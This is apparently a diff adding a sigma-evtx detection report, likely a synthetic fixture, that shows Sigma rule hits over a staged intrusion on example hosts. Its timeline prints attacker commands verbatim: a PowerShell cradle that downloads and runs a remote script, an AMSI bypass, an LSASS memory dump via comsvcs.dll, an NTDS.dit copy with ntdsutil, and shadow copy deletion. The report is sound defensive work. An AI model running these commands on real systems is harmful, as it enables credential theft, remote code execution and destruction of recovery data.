@@ -1,0 +1,159 @@
+sigma-evtx report
+  events          : 34 (34 in scope of at least one rule)
+  hosts           : DC01.corp.example, FS01.corp.example, WS01.corp.example
+  time range      : 2026-03-14 08:58:00Z  ->  2026-03-14 09:31:00Z
+  rules           : 22 detection, 5 correlation, 1 filter (0 skipped, see 'sigma-evtx rules --problems')
+  hits            : 19 from 19 rules  (critical 3  high 12  medium 4  low 0  informational 0)
+
+Rules that matched
+  CRITICAL         1x  Password Spray Followed by a Successful Logon (correlation)  [T1110.003, T1078]
+  CRITICAL         1x  LSASS Dump via comsvcs.dll MiniDump  [T1003.001]
+  CRITICAL         1x  Shadow Copies Deleted  [T1490]
+  HIGH             1x  Password Spray From One Source (correlation)  [T1110.003]
+  HIGH             1x  Office Application Spawns a Shell  [T1566.001, T1204.002]
+  HIGH             1x  Encoded PowerShell Command Contains a Download Cradle  [T1059.001, T1105]
+  HIGH             1x  PowerShell Download Cradle in Script Block  [T1059.001, T1105]
+  HIGH             1x  AMSI Bypass Attempt in PowerShell Script Block  [T1562.001]
+  HIGH             1x  Run Key Points at a User-Writable or Script Path  [T1547.001]
+  HIGH             1x  Kerberoasting - RC4 Tickets for Many SPNs (correlation)  [T1558.003]
+  HIGH             1x  Suspicious Process Access to LSASS  [T1003.001]
+  HIGH             1x  Service Installed That Runs a Shell or Lives in a Writable Path  [T1569.002, T1543.003]
+  HIGH             1x  NTDS.dit Copy via ntdsutil IFM  [T1003.003]
+  HIGH             1x  New Account Added to a Privileged Group (correlation)  [T1136.002, T1098]
+  HIGH             1x  Security Audit Log Cleared  [T1070.001]
+  MEDIUM           1x  PowerShell With Encoded Command  [T1059.001, T1027]
+  MEDIUM           1x  DNS Query for Paste Site or Tunnelling Service  [T1102, T1572]
+  MEDIUM           1x  PowerShell Connects to a Public IP Address  [T1071.001, T1059.001]
+  MEDIUM           1x  Discovery Burst - Several Recon Commands in a Short Time (correlation)  [T1033, T1069.002, T1482]
+
+Timeline
+
+HIGH          2026-03-14 08:58:00Z -> 08:58:48Z  Password Spray From One Source
+              host=DC01.corp.example  att&ck=T1110.003
+              value_count: 9 distinct TargetUserName in 9 events within 48s (window 10m)
+              IpAddress: 198.51.100.66
+                - 08:58:00Z DC01.corp.example Security/4625#1
+                - 08:58:06Z DC01.corp.example Security/4625#2
+                - 08:58:12Z DC01.corp.example Security/4625#3
+                - 08:58:18Z DC01.corp.example Security/4625#4
+                - 08:58:24Z DC01.corp.example Security/4625#5
+                - 08:58:30Z DC01.corp.example Security/4625#6
+                - ... 3 more
+
+CRITICAL      2026-03-14 08:58:48Z -> 09:02:10Z  Password Spray Followed by a Successful Logon
+              host=DC01.corp.example  att&ck=T1110.003,T1078
+              temporal_ordered: password_spray -> network_logon within 3m (window 30m)
+              IpAddress: 198.51.100.66
+                - 08:58:00Z DC01.corp.example Security/4625#1
+                - 08:58:06Z DC01.corp.example Security/4625#2
+                - 08:58:12Z DC01.corp.example Security/4625#3
+                - 08:58:18Z DC01.corp.example Security/4625#4
+                - 08:58:24Z DC01.corp.example Security/4625#5
+                - 08:58:30Z DC01.corp.example Security/4625#6
+                - ... 4 more
+
+HIGH          2026-03-14 09:05:02Z  Office Application Spawns a Shell
+              host=WS01.corp.example  att&ck=T1566.001,T1204.002  event=Microsoft-Windows-Sysmon/Operational/1#2
+              ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+              Image: C:\Windows\System32\cmd.exe
+              CommandLine: cmd.exe /c powershell -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQB...
+              User: CORP\alice
+
+HIGH          2026-03-14 09:05:02Z  Encoded PowerShell Command Contains a Download Cradle
+              host=WS01.corp.example  att&ck=T1059.001,T1105  event=Microsoft-Windows-Sysmon/Operational/1#3
+              CommandLine: powershell -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAG...
+              ParentImage: C:\Windows\System32\cmd.exe
+              Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+
+MEDIUM        2026-03-14 09:05:02Z  PowerShell With Encoded Command
+              host=WS01.corp.example  att&ck=T1059.001,T1027  event=Microsoft-Windows-Sysmon/Operational/1#3
+              CommandLine: powershell -nop -w hidden /enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAG...
+              ParentImage: C:\Windows\System32\cmd.exe
+              User: CORP\alice
+              Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+              OriginalFileName: PowerShell.EXE
+
+HIGH          2026-03-14 09:05:03Z  PowerShell Download Cradle in Script Block
+              host=WS01.corp.example  att&ck=T1059.001,T1105  event=Microsoft-Windows-PowerShell/Operational/4104#1
+              ScriptBlockText: IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.66/a.ps1')
+
+MEDIUM        2026-03-14 09:05:03Z  DNS Query for Paste Site or Tunnelling Service
+              host=WS01.corp.example  att&ck=T1102,T1572  event=Microsoft-Windows-Sysmon/Operational/22#4
+              Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+              QueryName: paste.ee
+
+MEDIUM        2026-03-14 09:05:03Z  PowerShell Connects to a Public IP Address
+              host=WS01.corp.example  att&ck=T1071.001,T1059.001  event=Microsoft-Windows-Sysmon/Operational/3#5
+              Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+              DestinationIp: 198.51.100.66
+              DestinationPort: 80
+              Initiated: true
+
+HIGH          2026-03-14 09:05:04Z  AMSI Bypass Attempt in PowerShell Script Block
+              host=WS01.corp.example  att&ck=T1562.001  event=Microsoft-Windows-PowerShell/Operational/4104#2
+              ScriptBlockText: [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+
+HIGH          2026-03-14 09:07:00Z  Run Key Points at a User-Writable or Script Path
+              host=WS01.corp.example  att&ck=T1547.001  event=Microsoft-Windows-Sysmon/Operational/13#6
+              TargetObject: HKU\S-1-5-21-3623811015-3361044348-30300820-1104\Software\Microsoft\Windows\CurrentVersion\Run\OneDriveUpdate
+              Details: C:\Users\alice\AppData\Roaming\Microsoft\odu.exe
+              Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+
+MEDIUM        2026-03-14 09:10:00Z -> 09:11:30Z  Discovery Burst - Several Recon Commands in a Short Time
+              host=WS01.corp.example  att&ck=T1033,T1069.002,T1482
+              temporal: 3 of 3 rules within 90s (window 5m)
+              Computer: WS01.corp.example
+              User: CORP\alice
+                - 09:10:00Z WS01.corp.example Microsoft-Windows-Sysmon/Operational/1#7
+                - 09:10:40Z WS01.corp.example Microsoft-Windows-Sysmon/Operational/1#8
+                - 09:11:30Z WS01.corp.example Microsoft-Windows-Sysmon/Operational/1#9
+
+HIGH          2026-03-14 09:12:00Z -> 09:12:03Z  Kerberoasting - RC4 Tickets for Many SPNs
+              host=DC01.corp.example  att&ck=T1558.003
+              value_count: 4 distinct ServiceName in 4 events within 3s (window 5m)
+              IpAddress: ::ffff:192.0.2.101
+                - 09:12:00Z DC01.corp.example Security/4769#11
+                - 09:12:01Z DC01.corp.example Security/4769#12
+                - 09:12:02Z DC01.corp.example Security/4769#13
+                - 09:12:03Z DC01.corp.example Security/4769#14
+
+CRITICAL      2026-03-14 09:15:00Z  LSASS Dump via comsvcs.dll MiniDump
+              host=WS01.corp.example  att&ck=T1003.001  event=Microsoft-Windows-Sysmon/Operational/1#10
+              CommandLine: rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Users\Public\lsass.dmp full
+              User: CORP\alice
+
+HIGH          2026-03-14 09:15:01Z  Suspicious Process Access to LSASS
+              host=WS01.corp.example  att&ck=T1003.001  event=Microsoft-Windows-Sysmon/Operational/10#11
+              SourceImage: C:\Windows\System32\rundll32.exe
+              GrantedAccess: 0x1fffff
+              CallTrace: C:\Windows\SYSTEM32\ntdll.dll+9d4c4|C:\Windows\System32\KERNELBASE.dll+2c13e|UNKNOWN
+              TargetImage: C:\Windows\system32\lsass.exe
+
+HIGH          2026-03-14 09:20:00Z  Service Installed That Runs a Shell or Lives in a Writable Path
+              host=DC01.corp.example  att&ck=T1569.002,T1543.003  event=System/7045#1
+              ServiceName: BTOBTO
+              ImagePath: %COMSPEC% /Q /c echo cd ^> \\127.0.0.1\C$\__output 2^>^&1 > %TEMP%\execute.bat & %COMSPEC% /Q /c %TEMP%\execute.bat & del %TEMP%\execute.bat
+              AccountName: LocalSystem
+
+HIGH          2026-03-14 09:22:00Z  NTDS.dit Copy via ntdsutil IFM
+              host=DC01.corp.example  att&ck=T1003.003  event=Security/4688#16
+              CommandLine: ntdsutil.exe "ac i ntds" "ifm" "create full C:\Windows\Temp\x" q q
+              User: CORP\svc_backup
+              Image: C:\Windows\System32\ntdsutil.exe
+
+HIGH          2026-03-14 09:25:00Z -> 09:26:30Z  New Account Added to a Privileged Group
+              host=DC01.corp.example  att&ck=T1136.002,T1098
+              temporal_ordered: user_created -> added_to_privileged_group within 90s (window 15m)
+              account_sid: S-1-5-21-3623811015-3361044348-30300820-1301
+                - 09:25:00Z DC01.corp.example Security/4720#17
+                - 09:26:30Z DC01.corp.example Security/4728#18
+
+CRITICAL      2026-03-14 09:30:00Z  Shadow Copies Deleted
+              host=FS01.corp.example  att&ck=T1490  event=Microsoft-Windows-Sysmon/Operational/1#1
+              CommandLine: vssadmin.exe delete shadows /all /quiet
+              User: CORP\helpdesk2
+              Image: C:\Windows\System32\vssadmin.exe
+
+HIGH          2026-03-14 09:31:00Z  Security Audit Log Cleared
+              host=DC01.corp.example  att&ck=T1070.001  event=Security/1102#19
+              SubjectUserName: helpdesk2
